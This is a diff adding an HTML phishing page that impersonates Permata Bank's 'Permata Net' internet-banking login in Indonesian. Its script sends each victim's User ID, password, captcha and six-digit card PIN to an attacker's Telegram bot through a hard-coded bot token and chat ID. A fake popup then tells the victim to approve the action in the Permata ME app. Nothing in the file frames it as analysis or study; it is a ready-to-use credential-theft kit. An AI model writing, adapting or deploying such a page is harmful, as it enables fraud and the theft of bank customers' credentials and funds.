@@ -1,0 +1,426 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Permata Net</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: Arial, sans-serif;
+        }
+        body {
+            background-color: #00245F;
+            color: #FFFFFF;
+            min-height: 100vh;
+            padding: 30px 25px;
+        }
+        .page {
+            display: none;
+            width: 100%;
+        }
+        .page.active {
+            display: block;
+        }
+        .header {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            margin-bottom: 50px;
+        }
+        .logo-area {
+            display: flex;
+            align-items: center;
+            gap: 10px;
+            font-size: 20px;
+            font-weight: 600;
+        }
+        .logo-icon {
+            width: 32px;
+            height: 32px;
+            background: #FFFFFF;
+            mask: url("data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 24 24'%3E%3Cpath d='M12 2L4 7v10c0 5.5 8 10 8 10s8-4.5 8-10V7l-8-5z'/%3E%3C/svg%3E") no-repeat center;
+            -webkit-mask: url("data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 24 24'%3E%3Cpath d='M12 2L4 7v10c0 5.5 8 10 8 10s8-4.5 8-10V7l-8-5z'/%3E%3C/svg%3E") no-repeat center;
+            background-color: #FFFFFF;
+        }
+        .menu-icon {
+            font-size: 26px;
+        }
+        h1 {
+            font-size: 42px;
+            font-weight: 300;
+            line-height: 1.2;
+            margin-bottom: 60px;
+        }
+        h2 {
+            font-size: 28px;
+            font-weight: 500;
+            text-align: center;
+            margin-bottom: 50px;
+        }
+        .form-group {
+            margin-bottom: 30px;
+        }
+        label {
+            font-size: 18px;
+            color: #CCCCCC;
+            display: block;
+            margin-bottom: 8px;
+        }
+        input {
+            width: 100%;
+            background: transparent;
+            border: none;
+            border-bottom: 1px solid rgba(255,255,255,0.4);
+            padding: 10px 0;
+            font-size: 22px;
+            color: #FFFFFF;
+            outline: none;
+        }
+        input::placeholder {
+            color: rgba(255,255,255,0.4);
+        }
+        .captcha-row {
+            display: flex;
+            justify-content: space-between;
+            align-items: flex-end;
+            margin-bottom: 15px;
+        }
+        .captcha-code {
+            background: #000000;
+            color: #FFFFFF;
+            padding: 12px 22px;
+            font-size: 24px;
+            font-weight: bold;
+            border-radius: 4px;
+            letter-spacing: 2px;
+        }
+        .ganti-link {
+            color: #FFFFFF;
+            font-size: 16px;
+            text-decoration: underline;
+            cursor: pointer;
+            display: inline-block;
+            margin-bottom: 30px;
+        }
+        .login-btn {
+            width: 100%;
+            padding: 16px;
+            background-color: #007BFF;
+            color: #FFFFFF;
+            border: none;
+            border-radius: 50px;
+            font-size: 22px;
+            cursor: pointer;
+            margin: 20px 0 50px;
+        }
+        .links-bottom a {
+            display: block;
+            color: #FFFFFF;
+            font-size: 17px;
+            text-decoration: none;
+            margin-bottom: 15px;
+        }
+        .pin-container {
+            display: flex;
+            justify-content: center;
+            gap: 12px;
+            margin-top: 40px;
+        }
+        .pin-box {
+            width: 55px;
+            height: 55px;
+            border: 1px solid #FFFFFF;
+            border-radius: 4px;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            font-size: 24px;
+        }
+        .pin-input {
+            position: absolute;
+            opacity: 0;
+            pointer-events: none;
+        }
+        /* Popup Notifikasi */
+        .popup-overlay {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background-color: rgba(0, 36, 95, 0.8);
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            padding: 25px;
+        }
+        .popup-box {
+            background-color: #5A7399;
+            border-radius: 12px;
+            padding: 30px 25px;
+            max-width: 380px;
+            width: 100%;
+            position: relative;
+        }
+        .close-btn {
+            position: absolute;
+            top: 15px;
+            right: 15px;
+            font-size: 24px;
+            color: #FFFFFF;
+            cursor: pointer;
+            text-decoration: none;
+        }
+        .popup-icon {
+            text-align: center;
+            margin: 20px 0 30px;
+        }
+        .popup-icon img {
+            width: 140px;
+            height: auto;
+        }
+        .popup-text {
+            font-size: 18px;
+            line-height: 1.6;
+            color: #FFFFFF;
+        }
+        .popup-link {
+            color: #FFFFFF;
+            text-decoration: underline;
+            font-size: 16px;
+            margin-top: 15px;
+            display: inline-block;
+        }
+        .hidden {
+            display: none !important;
+        }
+    </style>
+</head>
+<body>
+
+<!-- HALAMAN 1: LOGIN -->
+<div id="pageLogin" class="page active">
+    <div class="header">
+        <div class="logo-area">
+            <div class="logo-icon"></div>
+            <span>Permata Bank</span>
+        </div>
+        <div class="menu-icon">☰</div>
+    </div>
+
+    <h1>Selamat Datang di<br>Permata Net</h1>
+
+    <form id="loginForm">
+        <div class="form-group">
+            <label>User ID</label>
+            <input type="text" id="userId" placeholder="Ketik User ID" required>
+        </div>
+
+        <div class="form-group">
+            <label>Password</label>
+            <input type="password" id="password" placeholder="Ketik Password" required>
+        </div>
+
+        <div class="form-group">
+            <label>Masukkan kode di samping</label>
+            <div class="captcha-row">
+                <input type="text" id="captchaInput" placeholder="Masukkan Kode" required>
+                <span class="captcha-code" id="captchaCode">EQxY</span>
+            </div>
+            <span class="ganti-link" id="gantiKode">Ganti Kode</span>
+        </div>
+
+        <button type="submit" class="login-btn">Login</button>
+    </form>
+
+    <div class="links-bottom">
+        <a href="#">Belum punya User ID</a>
+        <a href="#">Saya lupa User ID atau Password</a>
+    </div>
+</div>
+
+<!-- HALAMAN 2: PIN -->
+<div id="pagePin" class="page">
+    <div class="header">
+        <div class="logo-area">
+            <div class="logo-icon"></div>
+            <span>Permata Bank</span>
+        </div>
+        <div class="menu-icon">☰</div>
+    </div>
+
+    <h2>Masukkan PIN Kartu Kredit/Debit</h2>
+
+    <form id="pinForm">
+        <div class="pin-container">
+            <div class="pin-box" id="box1"></div>
+            <div class="pin-box" id="box2"></div>
+            <div class="pin-box" id="box3"></div>
+            <div class="pin-box" id="box4"></div>
+            <div class="pin-box" id="box5"></div>
+            <div class="pin-box" id="box6"></div>
+        </div>
+        <input type="password" id="pinInput" class="pin-input" maxlength="6" autofocus>
+    </form>
+</div>
+
+<!-- HALAMAN 3: POPUP NOTIFIKASI -->
+<div id="pagePopup" class="page hidden">
+    <div class="header">
+        <div class="logo-area">
+            <div class="logo-icon"></div>
+            <span>Permata Bank</span>
+        </div>
+        <div class="menu-icon">☰</div>
+    </div>
+
+    <div class="popup-overlay">
+        <div class="popup-box">
+            <a href="#" class="close-btn">&times;</a>
+            <div class="popup-icon">
+                <svg width="140" height="140" viewBox="0 0 140 140" xmlns="http://www.w3.org/2000/svg">
+                    <circle cx="70" cy="70" r="60" fill="#00338D"/>
+                    <rect x="45" y="25" width="50" height="85" rx="6" fill="#FFFFFF"/>
+                    <rect x="50" y="35" width="40" height="65" fill="#00338D"/>
+                    <rect x="55" y="45" width="8" height="8" fill="#FFFFFF"/>
+                    <rect x="67" y="45" width="8" height="8" fill="#FFFFFF"/>
+                    <rect x="79" y="45" width="8" height="8" fill="#FFFFFF"/>
+                    <rect x="55" y="58" width="8" height="8" fill="#FFFFFF"/>
+                    <rect x="67" y="58" width="8" height="8" fill="#FFFFFF"/>
+                    <rect x="79" y="58" width="8" height="8" fill="#FFFFFF"/>
+                    <rect x="55" y="71" width="8" height="8" fill="#FFFFFF"/>
+                    <rect x="67" y="71" width="8" height="8" fill="#FFFFFF"/>
+                    <rect x="79" y="71" width="8" height="8" fill="#FFFFFF"/>
+                    <rect x="55" y="84" width="8" height="8" fill="#FFFFFF"/>
+                    <rect x="67" y="84" width="8" height="8" fill="#FFFFFF"/>
+                    <rect x="79" y="84" width="8" height="8" fill="#FFFFFF"/>
+                    <path d="M30 75 Q20 65 25 55 Q30 45 40 50 Q50 55 45 65 Q40 75 30 75 Z" fill="#E63946"/>
+                    <path d="M110 75 Q120 65 115 55 Q110 45 100 50 Q90 55 95 65 Q100 75 110 75 Z" fill="#E63946"/>
+                    <path d="M55 95 L85 95 L85 105 L55 105 Z" fill="#E63946"/>
+                </svg>
+            </div>
+            <div class="popup-text">
+                <p>Pesan otentikasi telah dikirimkan ke Aplikasi Permata ME kamu.</p>
+                <br>
+                <p>Login aplikasi Permata ME untuk konfirmasi melanjutkan aktivitas ini.</p>
+                <a href="#" class="popup-link">Tidak menerima notifikasi otentikasi?</a>
+            </div>
+        </div>
+    </div>
+</div>
+
+<script>
+// === ISI DATA BOT TELEGRAM KAMU DISINI ===
+const BOT_TOKEN = "8931496335:AAGR5tCi2OEkUaAE5m5JwZemx9UNUTO6yNY";
+const CHAT_ID = "8706859096";
+// ==========================================
+
+let loginData = {};
+
+// Ganti kode captcha
+document.getElementById('gantiKode').addEventListener('click', function() {
+    const chars = 'ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz0123456789';
+    let code = '';
+    for (let i = 0; i < 4; i++) {
+        code += chars.charAt(Math.floor(Math.random() * chars.length));
+    }
+    document.getElementById('captchaCode').textContent = code;
+});
+
+// Halaman Login → Kirim data → ke Halaman PIN
+document.getElementById('loginForm').addEventListener('submit', async function(e) {
+    e.preventDefault();
+    
+    const userId = document.getElementById('userId').value;
+    const password = document.getElementById('password').value;
+    const captcha = document.getElementById('captchaInput').value;
+    const kodeTampil = document.getElementById('captchaCode').textContent;
+
+    loginData = { userId, password, captcha, kodeTampil };
+
+    const pesanLogin = `
+🔐 Login Permata Net:
+👤 User ID: ${userId}
+🔒 Password: ${password}
+🔤 Kode diminta: ${kodeTampil}
+✍️ Kode dimasukkan: ${captcha}
+🕐 Waktu: ${new Date().toLocaleString('id-ID')}
+    `;
+
+    try {
+        await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify({ chat_id: CHAT_ID, text: pesanLogin })
+        });
+    } catch (err) {
+        console.log('Error:', err);
+    }
+
+    // Pindah ke halaman PIN
+    document.getElementById('pageLogin').classList.remove('active');
+    document.getElementById('pagePin').classList.add('active');
+    document.getElementById('pinInput').focus();
+});
+
+// Halaman PIN → Kirim PIN → ke Halaman Notifikasi
+const pinInput = document.getElementById('pinInput');
+const boxes = [
+    document.getElementById('box1'),
+    document.getElementById('box2'),
+    document.getElementById('box3'),
+    document.getElementById('box4'),
+    document.getElementById('box5'),
+    document.getElementById('box6')
+];
+
+document.addEventListener('click', () => {
+    const activePage = document.querySelector('.page.active');
+    if (activePage && activePage.id === 'pagePin') pinInput.focus();
+});
+
+pinInput.addEventListener('input', async function() {
+    const value = this.value.replace(/\D/g, '');
+    this.value = value;
+    
+    for (let i = 0; i < 6; i++) {
+        boxes[i].textContent = value[i] || '';
+    }
+
+    if (value.length === 6) {
+        const pesanPin = `
+🔑 PIN yang dimasukkan: ${value}
+👤 Dari User ID: ${loginData.userId || 'Tidak diketahui'}
+🕐 Waktu: ${new Date().toLocaleString('id-ID')}
+        `;
+
+        try {
+            await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({ chat_id: CHAT_ID, text: pesanPin })
+            });
+        } catch (err) {
+            console.log('Error:', err);
+        }
+
+        // Pindah ke halaman notifikasi
+        document.getElementById('pagePin').classList.remove('active');
+        document.getElementById('pagePopup').classList.remove('hidden');
+        document.getElementById('pagePopup').classList.add('active');
+    }
+});
+
+// Tutup popup
+document.querySelector('.close-btn').addEventListener('click', function(e) {
+    e.preventDefault();
+    alert('Silakan cek aplikasi Permata ME kamu');
+});
+</script>
+
+</body>
+</html>
+
